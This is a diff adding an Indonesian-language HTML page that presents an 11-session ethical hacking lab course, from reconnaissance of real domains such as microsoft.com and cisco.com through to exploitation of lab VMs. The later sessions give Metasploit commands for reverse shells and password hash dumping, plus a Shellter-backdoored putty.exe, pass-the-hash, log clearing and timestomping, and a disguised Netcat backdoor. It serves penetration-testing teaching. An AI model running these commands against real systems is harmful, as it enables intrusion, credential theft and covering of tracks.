@@ -1,0 +1,602 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Canvas Praktikum Ethical Hacking</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+
+    <!-- Chosen Palette: Slate and Indigo Light Theme -->
+    <!-- Application Structure Plan: The SPA is structured as an 'Interactive Learning Dashboard'. It uses a light, professional theme suitable for educational environments. The top section presents a macro-view of the curriculum using charts (Dashboard) to help users understand the distribution of tools and attack phases. The bottom section uses a master-detail layout: a vertical timeline of the 11 sessions on the left, and a dynamic content pane on the right. This allows users to easily navigate between lab sessions and consume complex technical commands step-by-step without losing their place in the overall syllabus. -->
+    <!-- Visualization & Content Choices: 
+    1. Tool Density Chart (Bar Chart, Chart.js): Shows the number of tools introduced per session to inform students of the technical load. 
+    2. Attack Phase Distribution (Doughnut Chart, Chart.js): Categorizes sessions into Pre-Attack, Attack, and Post-Attack to show the balance of the curriculum. 
+    3. Interactive Session Explorer (HTML/Tailwind + JS): Replaces the linear document with a clickable timeline and dynamic detail view, organizing objectives, lab setups, and terminal commands into digestible cards. Unicode icons are used instead of SVG for visual categorization.
+    -->
+    <!-- CONFIRMATION: NO SVG graphics used. NO Mermaid JS used. -->
+
+    <style>
+        .chart-container {
+            position: relative;
+            width: 100%;
+            max-width: 600px;
+            margin-left: auto;
+            margin-right: auto;
+            height: 300px;
+            max-height: 400px;
+        }
+        @media (min-width: 768px) {
+            .chart-container {
+                height: 350px;
+            }
+        }
+        .hide-scrollbar::-webkit-scrollbar {
+            display: none;
+        }
+        .hide-scrollbar {
+            -ms-overflow-style: none;
+            scrollbar-width: none;
+        }
+        .active-session {
+            background-color: #EEF2FF;
+            border-left-width: 4px;
+            border-left-color: #4F46E5;
+        }
+    </style>
+</head>
+<body class="bg-slate-50 text-slate-800 font-sans antialiased">
+
+    <nav class="bg-white border-b border-slate-200 sticky top-0 z-50">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex justify-between h-16 items-center">
+                <div class="flex items-center gap-3">
+                    <span class="text-2xl font-bold text-indigo-600">🛡️</span>
+                    <h1 class="text-xl font-bold text-slate-900 tracking-tight">Praktikum Ethical Hacking</h1>
+                </div>
+                <div class="text-sm text-slate-500 font-medium">
+                    Hands-on Lab Terkendali
+                </div>
+            </div>
+        </div>
+    </nav>
+
+    <main class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 py-8 space-y-12">
+
+        <section id="dashboard" class="space-y-6">
+            <div class="max-w-3xl">
+                <h2 class="text-2xl font-bold text-slate-900">Dasbor Analisis Kurikulum</h2>
+                <p class="mt-2 text-slate-600 leading-relaxed">
+                    Bagian ini menyajikan gambaran makro dari silabus praktikum. Visualisasi di bawah ini dirancang untuk memberikan pemahaman awal mengenai distribusi beban teknis (jumlah tools yang digunakan) dan pemetaan fase serangan siber secara keseluruhan sebelum Anda memasuki detail teknis setiap sesi.
+                </p>
+            </div>
+
+            <div class="grid grid-cols-1 lg:grid-cols-2 gap-6">
+                <div class="bg-white p-6 rounded-xl shadow-sm border border-slate-200 flex flex-col">
+                    <h3 class="text-lg font-semibold text-slate-800 mb-4 text-center">Beban Alat (Tools) per Sesi</h3>
+                    <div class="chart-container flex-grow">
+                        <canvas id="toolsChart"></canvas>
+                    </div>
+                </div>
+                <div class="bg-white p-6 rounded-xl shadow-sm border border-slate-200 flex flex-col">
+                    <h3 class="text-lg font-semibold text-slate-800 mb-4 text-center">Distribusi Fase Hacking</h3>
+                    <div class="chart-container flex-grow">
+                        <canvas id="phaseChart"></canvas>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="interactive-modules" class="space-y-6">
+            <div class="max-w-3xl">
+                <h2 class="text-2xl font-bold text-slate-900">Eksplorasi Sesi Praktikum</h2>
+                <p class="mt-2 text-slate-600 leading-relaxed">
+                    Eksplorasi langkah demi langkah dari 11 sesi praktikum. Gunakan navigasi di sebelah kiri untuk memilih sesi. Panel detail di sebelah kanan akan secara dinamis menampilkan objektif kompetensi, persiapan lingkungan lab (VM), serta instruksi baris perintah (command line) yang harus dieksekusi.
+                </p>
+            </div>
+
+            <div class="grid grid-cols-1 lg:grid-cols-12 gap-8 items-start">
+                
+                <aside class="lg:col-span-4 bg-white rounded-xl shadow-sm border border-slate-200 overflow-hidden sticky top-24">
+                    <div class="p-4 border-b border-slate-100 bg-slate-50">
+                        <h3 class="font-semibold text-slate-800">Daftar Modul (1 - 11)</h3>
+                    </div>
+                    <ul id="session-list" class="max-h-[600px] overflow-y-auto hide-scrollbar divide-y divide-slate-100">
+                    </ul>
+                </aside>
+
+                <article class="lg:col-span-8 bg-white rounded-xl shadow-sm border border-slate-200 min-h-[600px] flex flex-col" id="detail-pane">
+                    <div id="welcome-pane" class="flex-grow flex flex-col items-center justify-center p-12 text-center h-full">
+                        <span class="text-6xl mb-4">👈</span>
+                        <h3 class="text-2xl font-bold text-slate-800">Pilih Sesi Praktikum</h3>
+                        <p class="text-slate-500 mt-2 max-w-md">Klik salah satu modul pada menu di sebelah kiri untuk mulai membaca objektif, persiapan lab, dan instruksi teknis.</p>
+                    </div>
+
+                    <div id="content-pane" class="hidden flex-col h-full">
+                        <div class="p-6 md:p-8 border-b border-slate-100 bg-slate-50 rounded-t-xl">
+                            <div class="flex items-center gap-3 mb-2">
+                                <span id="content-icon" class="text-3xl"></span>
+                                <h2 id="content-title" class="text-2xl font-bold text-slate-900"></h2>
+                            </div>
+                            <span id="content-phase" class="inline-block px-3 py-1 bg-indigo-100 text-indigo-700 text-xs font-semibold rounded-full mt-2"></span>
+                        </div>
+
+                        <div class="p-6 md:p-8 space-y-8 flex-grow">
+                            
+                            <div>
+                                <h3 class="text-lg font-semibold text-slate-800 flex items-center gap-2 mb-3">
+                                    <span>🎯</span> Objektif Kompetensi
+                                </h3>
+                                <p id="content-objective" class="text-slate-600 leading-relaxed bg-slate-50 p-4 rounded-lg border border-slate-100"></p>
+                            </div>
+
+                            <div>
+                                <h3 class="text-lg font-semibold text-slate-800 flex items-center gap-2 mb-3">
+                                    <span>⚙️</span> Persiapan Lingkungan (Lab Setup)
+                                </h3>
+                                <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+                                    <div class="bg-blue-50 p-4 rounded-lg border border-blue-100">
+                                        <span class="block text-xs font-bold text-blue-600 uppercase tracking-wider mb-1">Attacker OS</span>
+                                        <p id="content-attacker" class="text-sm text-slate-700 font-medium"></p>
+                                    </div>
+                                    <div class="bg-rose-50 p-4 rounded-lg border border-rose-100">
+                                        <span class="block text-xs font-bold text-rose-600 uppercase tracking-wider mb-1">Target VM</span>
+                                        <p id="content-target" class="text-sm text-slate-700 font-medium"></p>
+                                    </div>
+                                    <div class="bg-emerald-50 p-4 rounded-lg border border-emerald-100 md:col-span-2">
+                                        <span class="block text-xs font-bold text-emerald-600 uppercase tracking-wider mb-1">Konfigurasi Network</span>
+                                        <p id="content-network" class="text-sm text-slate-700 font-medium"></p>
+                                    </div>
+                                </div>
+                            </div>
+
+                            <div>
+                                <h3 class="text-lg font-semibold text-slate-800 flex items-center gap-2 mb-3">
+                                    <span>💻</span> Instruksi Kerja & Syntax
+                                </h3>
+                                <div id="content-commands" class="space-y-4">
+                                </div>
+                            </div>
+
+                            <div class="bg-amber-50 rounded-xl border border-amber-200 p-6">
+                                <h3 class="text-lg font-semibold text-amber-900 flex items-center gap-2 mb-3">
+                                    <span>🏆</span> Misi Mandiri & Deliverable
+                                </h3>
+                                <div class="space-y-4">
+                                    <div>
+                                        <h4 class="text-sm font-bold text-amber-800">Tugas Eksplorasi:</h4>
+                                        <p id="content-mission-task" class="text-amber-900 text-sm mt-1"></p>
+                                    </div>
+                                    <div id="content-mission-code-container" class="hidden">
+                                        <pre class="bg-slate-900 text-green-400 p-3 rounded-lg text-sm overflow-x-auto font-mono"><code id="content-mission-code"></code></pre>
+                                    </div>
+                                    <div class="pt-2 border-t border-amber-200/50">
+                                        <h4 class="text-sm font-bold text-amber-800">Deliverable (Hasil Akhir):</h4>
+                                        <p id="content-mission-deliverable" class="text-amber-900 text-sm mt-1"></p>
+                                    </div>
+                                </div>
+                            </div>
+
+                        </div>
+                    </div>
+                </article>
+            </div>
+        </section>
+    </main>
+
+    <script>
+        const syllabusData = [
+            {
+                id: 1,
+                title: "Footprinting",
+                icon: "🌐",
+                phase: "Fase Informasi Awal (Fase Pasif & Semi-Aktif)",
+                phaseCategory: "Pre-Attack",
+                toolCount: 7,
+                objective: "Mahasiswa mampu mengumpulkan informasi domain publik, DNS record, struktur email, subdomain, dan sistem operasi eksternal target tanpa memicu alarm keamanan.",
+                setup: {
+                    attacker: "Kali Linux (dengan internet)",
+                    target: "microsoft.com, cisco.com, artemismarine.gr",
+                    network: "Network Adapter Kali Linux diatur ke mode NAT."
+                },
+                commands: [
+                    { desc: "Informasi Registrasi Domain", code: "whois microsoft.com" },
+                    { desc: "Query DNS Server", code: "nslookup microsoft.com\ndig microsoft.com" },
+                    { desc: "Identifikasi Teknologi Web", code: "whatweb www.microsoft.com\nwhatweb cisco.com" },
+                    { desc: "Pencarian Informasi Email & Host", code: "theHarvester -d microsoft.com -l 100 -b google -f myresult.html" },
+                    { desc: "Pemetaan Subdomain Skala Besar", code: "apt-get update && apt-get install sublist3r -y\nsublist3r -d microsoft.com" },
+                    { desc: "Analisis OS Pasif", code: "p0f -i eth0" }
+                ],
+                mission: {
+                    task: "Eksplorasi kerangka kerja recon-ng untuk melakukan footprinting yang lebih mendalam pada domain target.",
+                    code: "recon-ng\n# Di dalam shell recon-ng:\nshow modules\nuse recon/domains-vulnerabilities/xsstracer\nset source cisco\nrun",
+                    deliverable: "Laporan analisis subdomain Microsoft, hasil audit teknologi web menggunakan whatweb, dan rangkuman kerentanan yang ditemukan via recon-ng."
+                }
+            },
+            {
+                id: 2,
+                title: "Reconnaissance (Network Scanning)",
+                icon: "📡",
+                phase: "Fase Pengenalan Target Aktif (Network Mapping)",
+                phaseCategory: "Pre-Attack",
+                toolCount: 5,
+                objective: "Mahasiswa mampu mengidentifikasi host aktif dalam subnet lokal, mendeteksi port TCP/UDP yang terbuka, serta memetakan sistem operasi target menggunakan teknik stealth scan.",
+                setup: {
+                    attacker: "Kali Linux",
+                    target: "Metasploitable 1, Metasploitable 2, Kioptrix/Sedna/WAR",
+                    network: "Host-Only (Range: 192.168.242.0/24). Rute default: ip route add default via 192.168.242.2 dev eth0"
+                },
+                commands: [
+                    { desc: "Pemindaian Host Aktif (ARP Sweep)", code: "netdiscover -r 192.168.242.0/24" },
+                    { desc: "Ping Sweep Tanpa Resolusi Nama", code: "nmap -n -sn 192.168.242.0/24" },
+                    { desc: "Scan NetBIOS (Windows Hosts)", code: "nbtscan -r 192.168.242.0/24" },
+                    { desc: "Pemindaian Port TCP & Versi Layanan", code: "nano targets.txt  # Masukkan IP target yang aktif\nnmap -n -sS -O -sV -iL targets.txt -oA myscanresult" },
+                    { desc: "Pemindaian Firewall Menggunakan ICMP", code: "hping3 -1 192.168.242.137\nhping3 -8 1-1024 -S 192.168.242.137" }
+                ],
+                mission: {
+                    task: "Bandingkan perbedaan perilaku paket data antara pemindaian TCP Connect Scan (-sT), TCP Null Scan (-sN), dan TCP Xmas Scan (-sX) melalui Wireshark.",
+                    code: null,
+                    deliverable: "Fail XML hasil Nmap, file konversi HTML menggunakan xsltproc, serta hasil tangkapan layar Wireshark (SYN-ACK vs RST)."
+                }
+            },
+            {
+                id: 3,
+                title: "Enumeration (Sistem & Port Aktif)",
+                icon: "🔍",
+                phase: "Penggalian Informasi Aktif Tingkat Lanjut",
+                phaseCategory: "Pre-Attack",
+                toolCount: 3,
+                objective: "Mahasiswa mampu mengumpulkan informasi akun pengguna, shared folder, grup, proses sistem, dan informasi jaringan internal target melalui port SMB (139/445) dan SNMP (161).",
+                setup: {
+                    attacker: "Kali Linux (IP: 131.107.1.252/24)",
+                    target: "Windows 2000 Server (denweb1) & Windows Server 2003 (denweb2)",
+                    network: "Jaringan internal terisolasi Segmen Host-Only 131.107.1.0/24."
+                },
+                commands: [
+                    { desc: "Audit SMB Menggunakan Nmap NSE", code: "nmap -n --script smb-enum-shares 131.107.1.101\nnmap -n --script smb-enum-users 131.107.1.101\nnmap -n --script smb-enum-groups 131.107.1.101\nnmap -n --script smb-enum-services 131.107.1.101" },
+                    { desc: "SMB Enumeration Menggunakan Metasploit", code: "msfconsole\nuse auxiliary/scanner/smb/smb_enumshares\nset RHOSTS 131.107.1.101\nrun" },
+                    { desc: "SNMP Enumeration", code: "nmap -sU -p 161 131.107.1.254\nsnmp-check 131.107.1.254" }
+                ],
+                mission: {
+                    task: "Lakukan analisis mengapa teknik Anonymous SMB Enumeration pada Windows Server 2003 menghasilkan output yang jauh lebih sedikit dibandingkan Windows 2000.",
+                    code: null,
+                    deliverable: "Log eksekusi output perintah snmp-check dan laporan perbandingan hasil enumerasi SMB."
+                }
+            },
+            {
+                id: 4,
+                title: "Vulnerability Scan",
+                icon: "🩺",
+                phase: "Fase Penilaian Celah Keamanan (Vuln Assessment)",
+                phaseCategory: "Pre-Attack",
+                toolCount: 4,
+                objective: "Mahasiswa mampu mengoperasikan pemindai kerentanan berbasis jaringan, mengidentifikasi celah keamanan kritis, serta mendokumentasikannya ke dalam laporan terstruktur.",
+                setup: {
+                    attacker: "Kali Linux",
+                    target: "Metasploitable, Kioptrix (Sedna, WAR, BadStore)",
+                    network: "Mode Host-Only lokal."
+                },
+                commands: [
+                    { desc: "Pemindaian Celah Menggunakan Nmap Vuln", code: "nmap -n -sV --script vuln 192.168.242.138 -oX vuln_scan_result.xml" },
+                    { desc: "Konversi Laporan Nmap ke HTML", code: "xsltproc vuln_scan_result.xml -o vuln_scan_result.html\nfirefox vuln_scan_result.html" },
+                    { desc: "Inisialisasi OpenVAS", code: "openvas-start" },
+                    { desc: "Inisialisasi Nessus", code: "service nessusd start\n# Akses via https://localhost:8834" }
+                ],
+                mission: {
+                    task: "Temukan kerentanan SSL Padding Oracle Attack (Poodle) atau Apache Range Filter pada salah satu target Anda menggunakan NVD.",
+                    code: null,
+                    deliverable: "Tangkapan layar dashboard Greenbone/Nessus (Critical Vulns), laporan analisis mitigasi CVE, dan file HTML Nmap vuln script."
+                }
+            },
+            {
+                id: 5,
+                title: "Password Cracking",
+                icon: "🔑",
+                phase: "Fase Serangan Autentikasi Jaringan",
+                phaseCategory: "Attack",
+                toolCount: 6,
+                objective: "Mahasiswa mampu menyusun wordlist kustom, meluncurkan Dictionary Attack terhadap SSH/Postgres/MySQL/SMB, serta memahami perbedaan online dan offline cracking.",
+                setup: {
+                    attacker: "Kali Linux",
+                    target: "Metasploitable 2 (IP: 192.168.242.138 / 137)",
+                    network: "Mode Host-Only lokal."
+                },
+                commands: [
+                    { desc: "Pembuatan & Penyusunan Wordlist", code: "nano login.txt\nnano password.txt\nsort password.txt -o sorted_password.txt" },
+                    { desc: "Serangan Kamus Menggunakan Hydra (PostgreSQL)", code: "hydra -L login.txt -P password.txt 192.168.242.137 postgresql" },
+                    { desc: "Serangan Kamus Menggunakan Medusa", code: "medusa -M postgres -U login.txt -P password.txt -h 192.168.242.137 | grep -i \"success\"" },
+                    { desc: "Serangan Menggunakan Ncrack", code: "ncrack -U login.txt -P password.txt 192.168.242.137:postgresql" },
+                    { desc: "Brute Force SMB Nmap", code: "nmap -n -p 445 --script smb-brute --script-args userdb=login.txt,passdb=password.txt 192.168.242.137" }
+                ],
+                mission: {
+                    task: "Eksplorasi penggunaan utilitas hashcat untuk melakukan cracking hash kata sandi secara offline menggunakan akselerasi perangkat keras (GPU).",
+                    code: null,
+                    deliverable: "Bukti log terminal kredensial login yang berhasil ditembus pada servis target PostgreSQL."
+                }
+            },
+            {
+                id: 6,
+                title: "Exploitation - Target Linux",
+                icon: "🐧",
+                phase: "Fase Penetrasi Sistem (System Intrusion)",
+                phaseCategory: "Attack",
+                toolCount: 3,
+                objective: "Mahasiswa mampu mengeksploitasi pintu belakang (backdoor) layanan aktif, menggunakan Netcat, serta memicu eksekusi kode jarak jauh (RCE) via Java RMI.",
+                setup: {
+                    attacker: "Kali Linux",
+                    target: "Metasploitable 2 (IP: 192.168.242.138)",
+                    network: "Mode Host-Only lokal."
+                },
+                commands: [
+                    { desc: "Eksploitasi Celah Bind Shell (Port 1524)", code: "nc 192.168.242.138 1524\n# Di dalam shell:\nid\ncat /etc/shadow" },
+                    { desc: "Eksploitasi Backdoor VSFTPD (Port 21)", code: "msfconsole\nuse exploit/unix/ftp/vsftpd_234_backdoor\nset RHOSTS 192.168.242.138\nexploit" },
+                    { desc: "Eksploitasi Java RMI Server (Port 1099)", code: "use exploit/multi/misc/java_rmi_server\nset RHOSTS 192.168.242.138\nexploit\n# Di Meterpreter:\nsysinfo\nshell" }
+                ],
+                mission: {
+                    task: "Praktikkan langkah eksploitasi di atas, lalu ubah password salah satu user di dalam sistem target menggunakan perintah /usr/bin/passwd.",
+                    code: null,
+                    deliverable: "Dokumentasi langkah eksploitasi vsftpd & java_rmi_server dengan screenshot terminal saat berhasil membaca /etc/shadow."
+                }
+            },
+            {
+                id: 7,
+                title: "Windows Exploitation",
+                icon: "🪟",
+                phase: "Fase Eksploitasi Windows Enterprise",
+                phaseCategory: "Attack",
+                toolCount: 2,
+                objective: "Mahasiswa mampu mengeksploitasi kerentanan RPC DCOM (MS03-026) dan RPC NetAPI, mengekstrak basis data SAM via Meterpreter, serta mengaktifkan akses RDP.",
+                setup: {
+                    attacker: "Kali Linux (IP: 131.107.1.252)",
+                    target: "Windows 2000 (131.107.1.101) & Windows 2003 (131.107.1.254)",
+                    network: "Host-Only Segmen 131.107.1.0/24."
+                },
+                commands: [
+                    { desc: "Eksploitasi Win 2000 RPC DCOM (MS03-026)", code: "use exploit/windows/dcerpc/ms03_026_dcom\nset PAYLOAD windows/meterpreter/reverse_tcp\nset RHOSTS 131.107.1.101\nset LHOST 131.107.1.252\nset LPORT 443\nexploit" },
+                    { desc: "Ekstraksi Kredensial SAM Database", code: "hashdump" },
+                    { desc: "Pembuatan Backdoor Account (via shell cmd)", code: "execute -H -i -f cmd.exe\nnet user hacker p@ssw0rd /add\nnet local group administrators hacker /add" },
+                    { desc: "Aktivasi RDP Jarak Jauh", code: "run post/windows/manage/enable_rdp\n# Di terminal Kali baru:\nrdesktop 131.107.1.254" }
+                ],
+                mission: {
+                    task: "Ambil tangkapan layar desktop target Windows Server 2003 menggunakan perintah screenshot di Meterpreter setelah mengaktifkan RDP.",
+                    code: null,
+                    deliverable: "Gambar screenshot tampilan Windows Server 2003 di Kali Linux, beserta salinan hash SAM."
+                }
+            },
+            {
+                id: 8,
+                title: "Automated Exploitation (Armitage)",
+                icon: "🤖",
+                phase: "Manajemen Eksploitasi Grafis",
+                phaseCategory: "Attack",
+                toolCount: 2,
+                objective: "Mahasiswa mampu mengoperasikan konsol taktis Armitage untuk mengotomatisasi pemetaan vektor serangan secara grafis dan mengeksekusi serangan massal (Hail Mary).",
+                setup: {
+                    attacker: "Kali Linux (Metasploit v4 direkomendasikan)",
+                    target: "Windows 2000 & Windows Server 2003",
+                    network: "Host-Only Segmen 131.107.1.0/24."
+                },
+                commands: [
+                    { desc: "Konfigurasi DB PostgreSQL & Metasploit", code: "service postgresql start\nmsfdb init" },
+                    { desc: "Inisialisasi Armitage", code: "export MSF_DATABASE_CONFIG=/usr/share/metasploit-framework/config/database.yml\narmitage" },
+                    { desc: "Alur GUI Armitage", code: "# 1. Hosts -> Import Hosts (Pilih file XML Nessus)\n# 2. Attacks -> Find Attacks\n# 3. Klik Kanan Target -> Attack -> ms03_026_dcom\n# 4. Atau gunakan: Attacks -> Hail Mary" }
+                ],
+                mission: {
+                    task: "Gunakan fitur Pivoting melalui host Windows 2000 yang berhasil ditembus untuk memetakan jaringan lain di sekitarnya lewat konsol grafis Armitage.",
+                    code: null,
+                    deliverable: "Laporan skema serangan Armitage, screenshot target merah (hacked), dan log aktivitas Meterpreter shell dari GUI."
+                }
+            },
+            {
+                id: 9,
+                title: "Privilege Escalation",
+                icon: "⬆️",
+                phase: "Peningkatan Hak Istimewa Sistem",
+                phaseCategory: "Post-Attack",
+                toolCount: 2,
+                objective: "Mahasiswa mampu menyisipkan backdoor stealth via Shellter, bypass UAC, dan mendapatkan hak akses NT AUTHORITY\\SYSTEM.",
+                setup: {
+                    attacker: "Kali Linux (IP: 131.107.1.252)",
+                    target: "Windows 7 Ultimate (testwin7 - IP: 131.107.1.222)",
+                    network: "Host-Only Segmen 131.107.1.0/24."
+                },
+                commands: [
+                    { desc: "Konfigurasi Shellter", code: "Choose Operation Mode: A (Auto)\nPE Target: putty.exe\nEnable Stealth Mode: Y\nSelect Payload: 1 (Meterpreter Reverse TCP)\nLHOST: 131.107.1.252\nLPORT: 403" },
+                    { desc: "Listener Multi Handler", code: "use exploit/multi/handler\nset PAYLOAD windows/meterpreter/reverse_tcp\nset LHOST 131.107.1.252\nset LPORT 403\nexploit" },
+                    { desc: "Eksploitasi UAC Bypass", code: "# Kirim sesi ke background (Ctrl+Z)\nuse exploit/windows/local/bypassuac\nset SESSION 1\nset LHOST 131.107.1.252\nset LPORT 4444\nexploit" },
+                    { desc: "Eskalasi ke System", code: "getsystem\ngetuid  # Verifikasi NT AUTHORITY\\SYSTEM" }
+                ],
+                mission: {
+                    task: "Pelajari metode infeksi berbasis VBA Macro VBScript (VBA Script Infection Method) pada Excel dengan macro security set to low.",
+                    code: null,
+                    deliverable: "Dokumentasi bypass UAC, screenshot terminal hak akses SYSTEM, dan bukti login RDP."
+                }
+            },
+            {
+                id: 10,
+                title: "Post Exploitation (Pivoting)",
+                icon: "🕵️",
+                phase: "Pergeseran Target & Forensics Evasion",
+                phaseCategory: "Post-Attack",
+                toolCount: 4,
+                objective: "Mahasiswa mampu melakukan pivoting internal, Pass-the-Hash, Timestomp evasion, dan membersihkan event log.",
+                setup: {
+                    attacker: "Kali Linux (IP: 192.168.1.252)",
+                    target: "Win 7 (Dual NIC), Win 2003, Win 2000",
+                    network: "Routing antar segmen 192.168.1.0/24 dan 131.107.1.0/24."
+                },
+                commands: [
+                    { desc: "Otomatisasi Script (.rc)", code: "nano multi_tcp.rc\n# Isi dengan sintaks handler\nmsfconsole -r multi_tcp.rc" },
+                    { desc: "Pivoting Jaringan", code: "run autoroute -s 131.107.1.0/24\nrun autoroute -p" },
+                    { desc: "Serangan Pass-the-Hash (PSExec)", code: "use exploit/windows/smb/psexec\nset RHOSTS 131.107.1.254\nset SMBUser Administrator\nset SMBPass [Hash_LM:NTLM_Hasil_Hashdump]\nset LPORT 6666\nexploit" },
+                    { desc: "Timestomp & Clear Logs", code: "timestomp hack.txt -f C:\\\\windows\\\\system32\\\\cmd.exe\nclearev" }
+                ],
+                mission: {
+                    task: "Eksplorasi modul analyze/john/crack_hashes di Metasploit untuk melakukan cracking offline terhadap hash kata sandi.",
+                    code: null,
+                    deliverable: "Bukti tabel routing pivoting, log serangan Pass-the-Hash, dan perbandingan waktu file hack.txt via timestomp."
+                }
+            },
+            {
+                id: 11,
+                title: "Maintaining Access",
+                icon: "⚓",
+                phase: "Instalasi Backdoor & Persistensi",
+                phaseCategory: "Post-Attack",
+                toolCount: 3,
+                objective: "Mahasiswa mampu mengonfigurasi persistensi VBScript auto-run registri, dan melakukan kamuflase backdoor Netcat.",
+                setup: {
+                    attacker: "Kali Linux (IP: 131.107.1.252)",
+                    target: "Windows Server 2003 (denweb2 - IP: 131.107.1.254)",
+                    network: "Host-Only Segmen 131.107.1.0/24."
+                },
+                commands: [
+                    { desc: "Persistensi Meterpreter Bawaan", code: "run persistence -X -U -p 443 -r 131.107.1.252" },
+                    { desc: "Verifikasi Registri", code: "# Via target Windows\n# Cek: HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" },
+                    { desc: "Instalasi Backdoor Netcat Terselubung", code: "upload /usr/share/windows-binaries/nc.exe C:\\\\WINDOWS\\Temp\\\\win_ntsvr.exe\n# Di shell Windows target:\nC:\\WINDOWS\\Temp\\win_ntsvr.exe -L -p 1337 -e cmd.exe" },
+                    { desc: "Koneksi Balik Manual", code: "nc -v 131.107.1.254 1337" }
+                ],
+                mission: {
+                    task: "Buat skrip VBScript kustom (test.vbs) yang secara otomatis mematikan proteksi firewall lokal pada target saat dijalankan.",
+                    code: null,
+                    deliverable: "Bukti entri registri auto-run, log koneksi balik otomatis setelah restart, dan interaksi shell via kamuflase Netcat."
+                }
+            }
+        ];
+
+        function initDashboardCharts() {
+            const labels = syllabusData.map(s => `S${s.id}`);
+            const toolCounts = syllabusData.map(s => s.toolCount);
+
+            const ctxBar = document.getElementById('toolsChart').getContext('2d');
+            new Chart(ctxBar, {
+                type: 'bar',
+                data: {
+                    labels: labels,
+                    datasets: [{
+                        label: 'Jumlah Tools/Perintah',
+                        data: toolCounts,
+                        backgroundColor: '#6366F1',
+                        borderRadius: 4
+                    }]
+                },
+                options: {
+                    responsive: true,
+                    maintainAspectRatio: false,
+                    plugins: {
+                        legend: { display: false },
+                        tooltip: {
+                            callbacks: {
+                                title: (items) => syllabusData[items[0].dataIndex].title
+                            }
+                        }
+                    },
+                    scales: {
+                        y: { beginAtZero: true, ticks: { precision: 0 } }
+                    }
+                }
+            });
+
+            const phases = { 'Pre-Attack': 0, 'Attack': 0, 'Post-Attack': 0 };
+            syllabusData.forEach(s => phases[s.phaseCategory]++);
+
+            const ctxDoughnut = document.getElementById('phaseChart').getContext('2d');
+            new Chart(ctxDoughnut, {
+                type: 'doughnut',
+                data: {
+                    labels: ['Pre-Attack (S1-S4)', 'Attack (S5-S8)', 'Post-Attack (S9-S11)'],
+                    datasets: [{
+                        data: [phases['Pre-Attack'], phases['Attack'], phases['Post-Attack']],
+                        backgroundColor: ['#38BDF8', '#FB7185', '#34D399'],
+                        borderWidth: 0,
+                        hoverOffset: 4
+                    }]
+                },
+                options: {
+                    responsive: true,
+                    maintainAspectRatio: false,
+                    cutout: '65%',
+                    plugins: {
+                        legend: { position: 'bottom' }
+                    }
+                }
+            });
+        }
+
+        function renderSessionList() {
+            const listEl = document.getElementById('session-list');
+            syllabusData.forEach(session => {
+                const li = document.createElement('li');
+                li.className = 'cursor-pointer hover:bg-slate-50 transition-colors duration-150';
+                li.innerHTML = `
+                    <button class="w-full text-left px-4 py-4 flex items-start gap-3 focus:outline-none" onclick="loadSession(${session.id}, this)">
+                        <span class="text-xl mt-0.5">${session.icon}</span>
+                        <div>
+                            <span class="block text-xs font-bold text-indigo-500 mb-1">SESI 0${session.id}</span>
+                            <span class="block text-sm font-semibold text-slate-800">${session.title}</span>
+                        </div>
+                    </button>
+                `;
+                listEl.appendChild(li);
+            });
+        }
+
+        function loadSession(id, btnElement) {
+            document.querySelectorAll('#session-list li').forEach(li => li.classList.remove('active-session'));
+            if(btnElement) btnElement.parentElement.classList.add('active-session');
+
+            const session = syllabusData.find(s => s.id === id);
+            if (!session) return;
+
+            document.getElementById('welcome-pane').classList.add('hidden');
+            document.getElementById('content-pane').classList.remove('hidden');
+            document.getElementById('content-pane').classList.add('flex');
+
+            document.getElementById('content-icon').textContent = session.icon;
+            document.getElementById('content-title').textContent = session.title;
+            document.getElementById('content-phase').textContent = session.phase;
+            document.getElementById('content-objective').textContent = session.objective;
+            
+            document.getElementById('content-attacker').textContent = session.setup.attacker;
+            document.getElementById('content-target').textContent = session.setup.target;
+            document.getElementById('content-network').textContent = session.setup.network;
+
+            const commandsContainer = document.getElementById('content-commands');
+            commandsContainer.innerHTML = '';
+            session.commands.forEach(cmd => {
+                const cmdBlock = document.createElement('div');
+                cmdBlock.className = 'bg-slate-900 rounded-lg overflow-hidden border border-slate-800';
+                cmdBlock.innerHTML = `
+                    <div class="bg-slate-800 px-4 py-2 flex justify-between items-center">
+                        <span class="text-xs text-slate-300 font-medium">${cmd.desc}</span>
+                    </div>
+                    <div class="p-4 overflow-x-auto hide-scrollbar">
+                        <pre class="font-mono text-sm text-green-400 whitespace-pre"><code>${cmd.code}</code></pre>
+                    </div>
+                `;
+                commandsContainer.appendChild(cmdBlock);
+            });
+
+            document.getElementById('content-mission-task').textContent = session.mission.task;
+            document.getElementById('content-mission-deliverable').textContent = session.mission.deliverable;
+            
+            const codeContainer = document.getElementById('content-mission-code-container');
+            if (session.mission.code) {
+                codeContainer.classList.remove('hidden');
+                document.getElementById('content-mission-code').textContent = session.mission.code;
+            } else {
+                codeContainer.classList.add('hidden');
+            }
+
+            if (window.innerWidth < 1024) {
+                document.getElementById('detail-pane').scrollIntoView({ behavior: 'smooth' });
+            }
+        }
+
+        document.addEventListener('DOMContentLoaded', () => {
+            initDashboardCharts();
+            renderSessionList();
+        });
+    </script>
+</body>
+</html>
